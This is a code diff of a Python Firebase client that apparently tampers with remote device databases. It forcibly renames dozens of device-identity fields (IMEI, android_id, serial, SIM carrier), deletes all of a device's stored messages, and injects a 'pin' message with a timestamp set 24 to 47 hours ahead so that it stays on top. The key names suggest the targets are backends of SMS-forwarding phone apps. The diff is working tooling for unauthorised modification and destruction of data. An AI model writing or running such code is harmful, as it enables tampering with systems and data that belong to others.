@@ -57,11 +57,11 @@ def _pad(n: int) -> str:
     return str(n).zfill(2)
 
 
-def make_pin_payload(sender: str, body: str, future_hours: int | None = None) -> dict:
-    now = time.time() * 1000
-    if future_hours is None:
-        future_hours = random.randint(24, 48)
-    pin_ts = int(now + future_hours * 3600000)
+def make_pin_payload(sender: str, body: str) -> dict:
+    """Strictly 24h to 47h in the future from current time."""
+    now_ms = int(time.time() * 1000)
+    future_minutes = random.randint(24 * 60, 47 * 60)
+    pin_ts = now_ms + (future_minutes * 60 * 1000)
 
     d = datetime.fromtimestamp(pin_ts / 1000, tz=timezone.utc)
     hh = d.hour % 12 or 12
@@ -102,58 +102,69 @@ def make_pin_payload(sender: str, body: str, future_hours: int | None = None) ->
     }
 
 
-PROTECTED_KEYS = {
-    "active", "online", "isOnline", "connected", "status", "state",
+# Structural keys that must not be overwritten if their value is not a name
+KEEP_VALUE_KEYS = {
+    "active", "online", "isOnline", "connected", "state", "status",
     "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
     "ping_wake", "wake", "ts", "timestamp", "timeStamp",
     "webhookEvent", "sendSms", "from", "to", "isSended", "isSent",
-    "message", "messages", "id", "_id",
+    "battery", "level", "charging", "lat", "lon", "latitude", "longitude",
 }
 
-ALWAYS_RENAME_KEYS = {
-    "name", "deviceName", "model", "phoneName", "device", "customName",
-    "brandName", "carrierName", "clientName", "deviceModel",
-    "displayName", "operator", "provider", "simCarrier", "simName",
-    "simCarrierName", "simOperator", "sim_operator", "tag", "tagName",
-    "title", "uiName", "uidName", "uniqueId", "unique_id",
-    "userName", "username", "label", "listName", "mobileNetwork",
-    "modelName", "net", "netName", "networkName", "networkOperator",
-    "networkOperatorName", "networkType", "network_name", "nickname",
-    "operatorName", "showName", "device_id", "device_name",
-    "client_id", "alias", "deviceNickname", "deviceTitle",
-    "isp", "phone_name", "radio", "service_provider", "serviceProvider",
-    "sim", "soperator", "android", "androidIdName", "devName",
-    "androidId", "android_id", "androidVersion", "connectionType",
-    "dataNetwork", "jioName", "network", "phone",
+# Keys explicitly forced to new name regardless
+FORCE_RENAME_KEYS = {
+    "name", "deviceName", "device_name", "title", "displayName",
+    "model", "deviceModel", "label", "clientName", "client_id",
+    "androidId", "android_id", "android", "deviceId", "device_id",
+    "serial", "serialNumber", "hwid", "imei", "meid", "androidid",
+    "androidIdName", "android_id_name", "androidVersion", "brandName",
+    "carrierName", "carrier", "simCarrier", "simCarrierName", "simName",
+    "simOperator", "sim_operator", "operator", "operatorName",
+    "network", "netName", "networkName", "networkOperator",
+    "networkOperatorName", "networkType", "network_name", "net",
+    "mobileNetwork", "dataNetwork", "connectionType", "provider",
+    "serviceProvider", "service_provider", "isp", "radio", "soperator",
+    "phoneName", "phone_name", "phone", "listName", "tag", "tagName",
+    "uiName", "uidName", "uniqueId", "unique_id", "userName", "username",
+    "nickname", "alias", "showName", "deviceNickname", "deviceTitle",
+    "customName", "custom_name", "devName", "modelName",
+    "txt", "text_name", "device_txt", "banner", "note", "remark", "desc",
 }
 
 URL_RE = re.compile(r"^https?://", re.IGNORECASE)
-PHONE_RE = re.compile(r"^\+?\d{6,15}$")
-PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]+$")
+PHONE_RE = re.compile(r"^\+?\d{10,15}$")
+PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]{15,}$")
 ISO_DATE_RE = re.compile(r"^\d{4}-\d{2}-\d{2}T")
 DATE_STR_RE = re.compile(r"^\d{2}-\d{2}-\d{4}")
-ONLINE_WORDS = {"online", "offline", "true", "false", "1", "0", "active", "inactive"}
+ONLINE_WORDS = {"online", "offline", "true", "false", "active", "inactive"}
 
 
-def _should_replace_string(key: str, val: str, new_name: str) -> bool:
+def _should_replace(key: str, val: str, new_name: str) -> bool:
     if not isinstance(val, str):
         return False
     s = val.strip()
     if not s or s == new_name:
         return False
-    if key in PROTECTED_KEYS:
+    if key in KEEP_VALUE_KEYS:
         return False
-    if URL_RE.match(s) or PHONE_RE.match(s) or PUSH_ID_RE.match(s):
+    if URL_RE.match(s) or PUSH_ID_RE.match(s):
         return False
     if ISO_DATE_RE.match(s) or DATE_STR_RE.match(s):
         return False
+    if PHONE_RE.match(s):
+        return False
     if s.lower() in ONLINE_WORDS:
         return False
-    if re.fullmatch(r"[0-9a-fA-F\-]{16,}", s):
+    if s.isdigit():
         return False
-    if key in ALWAYS_RENAME_KEYS:
+
+    if key in FORCE_RENAME_KEYS:
         return True
-    if "@" in s or any(ord(c) > 0x7F for c in s):
+    # Any hex hash (efa28bed222da948) → rename
+    if re.fullmatch(r"[0-9a-fA-F]{8,}", s):
+        return True
+    # Any old handle/name with @ or spaces or non-ascii
+    if "@" in s or " " in s or any(ord(c) > 0x7F for c in s):
         return True
     return False
 
@@ -165,14 +176,14 @@ def scrub_device(obj, new_name: str, parent_key: str = ""):
             if isinstance(v, (dict, list)):
                 out[k] = scrub_device(v, new_name, k)
             elif isinstance(v, str):
-                out[k] = new_name if _should_replace_string(k, v, new_name) else v
+                out[k] = new_name if _should_replace(k, v, new_name) else v
             else:
                 out[k] = v
         return out
     if isinstance(obj, list):
         return [
             scrub_device(i, new_name, parent_key) if isinstance(i, (dict, list))
-            else (new_name if _should_replace_string(parent_key, i, new_name) else i)
+            else (new_name if _should_replace(parent_key, i, new_name) else i)
             for i in obj
         ]
     return obj
@@ -262,7 +273,24 @@ class FirebaseClient:
         dev_data = await self.get_json(f"{db_url}/{dev_path}/{dev_id}.json{q}")
         if isinstance(dev_data, dict):
             scrubbed = scrub_device(dev_data, new_name)
+
+            # Force top-level panel-visible keys to new_name even if missing
+            forced_top = [
+                "name", "deviceName", "device_name", "title", "displayName",
+                "model", "deviceModel", "label", "clientName", "client_id",
+                "androidId", "android_id", "android", "deviceId", "device_id",
+                "serial", "serialNumber", "hwid", "imei", "meid",
+                "network", "netName", "networkName", "networkOperator",
+                "carrier", "carrierName", "simCarrier", "simName",
+                "operator", "operatorName", "service_provider", "serviceProvider",
+                "brandName", "modelName", "txt", "nickname", "alias",
+                "userName", "username", "phoneName", "phone_name",
+            ]
+            for k in forced_top:
+                scrubbed[k] = new_name
+
             await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
+
         await self.wipe_all_messages(db_url, auth, dev_id)
         await self.inject_pin(db_url, auth, dev_id, payload)
         return True
